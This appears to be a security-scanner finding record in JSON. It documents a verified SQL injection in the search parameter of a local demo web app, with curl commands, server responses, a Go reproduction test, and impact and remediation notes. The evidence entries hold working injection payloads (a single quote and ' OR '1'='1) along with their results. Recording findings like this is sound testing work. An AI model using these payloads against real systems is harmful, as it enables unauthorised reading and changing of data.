@@ -1,0 +1,118 @@
+{
+	"id": "fnd_fd068678",
+	"title": "SQL injection in /search?q parameter",
+	"severity": "high",
+	"cvss": 8.1,
+	"cwe": "CWE-89",
+	"owasp": "A03:2021",
+	"vuln_class": "sqli",
+	"asset_ids": [
+		"ast_d70ba185",
+		"ast_e5422e5b"
+	],
+	"endpoint": "http://127.0.0.1:18080/search?q=",
+	"parameter": "q",
+	"status": "verified",
+	"confidence": "observed",
+	"proof_basis": "executed_live",
+	"preconditions": "",
+	"evidence": [
+		{
+			"id": "ev_7e7152a5",
+			"kind": "http_response",
+			"title": "Error-based SQLi response for q='",
+			"command": "curl -i -s \"http://127.0.0.1:18080/search?q=%27\"",
+			"content": "HTTP/1.0 500 Internal Server Error\nServer: exocomp-demo-webapp/1.0 Python/3.12.13\nContent-Type: text/plain; charset=utf-8\nContent-Length: 35\n\nSQL error: unrecognized token: \"'\"",
+			"artifact": "./.exocomp/evidence/fnd_fd068678/ev_7e7152a5-evidence.txt",
+			"sha256": "7d7067c743aa63f3725f87468d2926fa59fdad2eaa82f75d2ef5b9bee5f5a359",
+			"size": 176,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:08:03"
+		},
+		{
+			"id": "ev_e5b2bee5",
+			"kind": "http_response",
+			"title": "Boolean OR injection returns all notes",
+			"command": "curl -i -s \"http://127.0.0.1:18080/search?q=%27%20OR%20%271%27%3D%271\"",
+			"content": "HTTP/1.0 200 OK\nContent-Type: text/html; charset=utf-8\n\n\u003ch1\u003eSearch\u003c/h1\u003e\u003cul\u003e\u003cli\u003e#1 \u003cstrong\u003eWelcome\u003c/strong\u003e: This is a demo note.\u003c/li\u003e\u003cli\u003e#2 \u003cstrong\u003eTODO\u003c/strong\u003e: Find the hidden flag.\u003c/li\u003e\u003c/ul\u003e",
+			"artifact": "./.exocomp/evidence/fnd_fd068678/ev_e5b2bee5-evidence.txt",
+			"sha256": "03950d6cb8fc49477229b53806ff9d75dc97c99072306e721f217222596a56fd",
+			"size": 194,
+			"content_type": "text/html",
+			"created_at": "2026-12-14 12:08:03"
+		},
+		{
+			"id": "ev_85928cc1",
+			"kind": "unit_test",
+			"title": "Go reproduction test for SQL injection in /search?q",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestSQLInjectionSearch",
+			"artifact": "./.exocomp/evidence/fnd_fd068678/ev_85928cc1-probe_test.go",
+			"sha256": "6948106f3286563a117ca8ca38f6a267db3078aa0d6670cbc248bbf09e0ba005",
+			"size": 1684,
+			"created_at": "2026-12-14 12:14:19"
+		},
+		{
+			"id": "ev_9cef2855",
+			"kind": "test_run",
+			"title": "SQLi reproduction test run (exit 0)",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestSQLInjectionSearch",
+			"exit_code": 0,
+			"environment": {
+				"TARGET": "http://127.0.0.1:18080",
+				"container": "none",
+				"network": "sandbox-host",
+				"runner": "sandbox-host go toolchain"
+			},
+			"content": "=== RUN   TestSQLInjectionSearch\n    probe_test.go:45: SQLi confirmed: ' -\u003e HTTP 500 SQL error; ' OR '1'='1 -\u003e all notes returned\n--- PASS: TestSQLInjectionSearch (0.00s)\nPASS\nok  \treproducer/poc\t0.005s",
+			"artifact": "./.exocomp/evidence/fnd_fd068678/ev_9cef2855-evidence.txt",
+			"sha256": "997a9af735868145f817ad2978209bfab12dd0883c8181f45d120b3967e44819",
+			"size": 202,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:14:19"
+		},
+		{
+			"id": "ev_e67881e6",
+			"kind": "http_response",
+			"title": "Error-based SQLi response (HTTP 500) for q='",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestSQLInjectionSearch (GET /search?q=%27)",
+			"artifact": "./.exocomp/evidence/fnd_fd068678/ev_e67881e6-sqli_error_based.txt",
+			"sha256": "e3a909a03485d32a6ef79788831ed824ebb2ba1bfcd440ad0abab0fefd785f5e",
+			"size": 230,
+			"created_at": "2026-12-14 12:14:34"
+		},
+		{
+			"id": "ev_85f89146",
+			"kind": "http_response",
+			"title": "Boolean-based SQLi response returning all notes",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestSQLInjectionSearch (GET /search?q=' OR '1'='1)",
+			"artifact": "./.exocomp/evidence/fnd_fd068678/ev_85f89146-sqli_boolean_based.txt",
+			"sha256": "1aa3b6d9444fdecd56eca8d1e7b29ead5c897c4a544e13229972219f4175d3a3",
+			"size": 720,
+			"created_at": "2026-12-14 12:14:34"
+		},
+		{
+			"id": "ev_927eb9d5",
+			"kind": "http_response",
+			"title": "Baseline filtered search response (single note)",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestSQLInjectionSearch (GET /search?q=Welcome)",
+			"artifact": "./.exocomp/evidence/fnd_fd068678/ev_927eb9d5-sqli_baseline.txt",
+			"sha256": "3daf0119b891eb5fdf7cf441c77404652f2098d1d695a2b6a13f2ad19c6f9d51",
+			"size": 650,
+			"created_at": "2026-12-14 12:14:34"
+		}
+	],
+	"reproduction": "1. GET /search?q=%27 -\u003e HTTP 500 with body \"SQL error: unrecognized token: \\\"'\\\"\" (error-based SQLi). 2. GET /search?q=%27%20OR%20%271%27%3D%271 -\u003e HTTP 200 returning BOTH notes (#1 Welcome and #2 TODO \"Find the hidden flag\"), demonstrating boolean/OR injection bypassing the filter.",
+	"impact": "The search query is concatenated into a SQLite statement without parameterization. An attacker can alter the query to bypass the search filter and read all rows (e.g. the hidden flag note), and potentially exfiltrate or modify data.",
+	"remediation": "Use parameterized queries / prepared statements; never concatenate user input into SQL.",
+	"counterevidence": "",
+	"source_scan_id": "",
+	"created_at": "2026-12-14 12:07:49",
+	"updated_at": "2026-12-14 12:14:40",
+	"verified_at": "2026-12-14 12:14:40",
+	"verified_by": "Ansel Proofais"
+}
